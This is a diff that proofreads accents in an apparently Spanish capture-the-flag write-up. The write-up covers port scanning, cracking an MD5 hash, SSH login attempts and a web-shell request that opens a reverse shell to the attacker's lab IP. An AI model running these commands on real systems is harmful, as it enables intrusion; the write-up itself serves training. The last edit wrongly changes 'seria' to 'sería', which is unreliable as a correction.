@@ -103,9 +103,9 @@ Host Exposure Summary
 
 Tenemos 2 puertos abiertos:
 - 22 para conexión por *SSH*
-- 80 para paginas web por *HTTP*
+- 80 para páginas web por *HTTP*
 
-Veamos que podemos ver en la web.
+Veamos qué podemos ver en la web.
 
 Pero solo tenemos la página por defecto de *Apache* con los logos de *Ubuntu*.
 
@@ -137,7 +137,7 @@ Finished
 ===============================================================
 ```
 
-Parece que solo tenemos una vía de estudio y es la carpeta **uploads**, veamos que tiene.
+Parece que solo tenemos una vía de estudio y es la carpeta **uploads**, veamos qué tiene.
 
 ```http
 Index of /uploads
@@ -148,9 +148,9 @@ Index of /uploads
 Apache/2.4.58 (Ubuntu) Server at 10.0.11.15 Port 80
 ```
 
-Parece que tenemos un fichero *PHP* y un *TXT*, veamos que podemos sacar.
+Parece que tenemos un fichero *PHP* y un *TXT*, veamos qué podemos sacar.
 
-En el fichero *TXT* nos encontramos con un texto y parece estar codificado `913026c7754df0fbdc89b75007ad5a66` así que vamos a ver que nos dice.
+En el fichero *TXT* nos encontramos con un texto y parece estar codificado `913026c7754df0fbdc89b75007ad5a66` así que vamos a ver qué nos dice.
 
 ```bash
  hashcat -m 0 informebrocoli.txt /usr/share/wordlists/rockyou.txt
@@ -269,7 +269,7 @@ Podemos ver usuarios interesantes:
 - brocolon
 - brocoli
 
-Con los usuarios en mano y la contraseña que obtuvimos antes ya podemos intentar acceder por *SSH* a la maquina objetivo.
+Con los usuarios en mano y la contraseña que obtuvimos antes ya podemos intentar acceder por *SSH* a la máquina objetivo.
 
 ```bash
  ssh brocolon@$TARGET
@@ -309,7 +309,7 @@ Pero ninguna funcionó, así que usaremos la `web shell` para generar una `rever
 http://10.0.11.15/uploads/brocoli.php?cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/10.0.11.11/443%200%3E%261%27
 ```
 
-Con este comando codificado en formato *URL* obtenemos la conexión contra nuestra maquina.
+Con este comando codificado en formato *URL* obtenemos la conexión contra nuestra máquina.
 
 ```bash
  penelope -p 443
@@ -420,4 +420,4 @@ congrats.txt  root.txt
 
 Con esto ya hemos terminado el laboratorio.
 
-Ha sido interesante escalar privilegios a través de distintos usuarios y aprovechar la existencia directa de una `web shell`, lo cual constituye una falla de seguridad bastante seria.
+Ha sido interesante escalar privilegios a través de distintos usuarios y aprovechar la existencia directa de una `web shell`, lo cual constituye una falla de seguridad bastante sería.
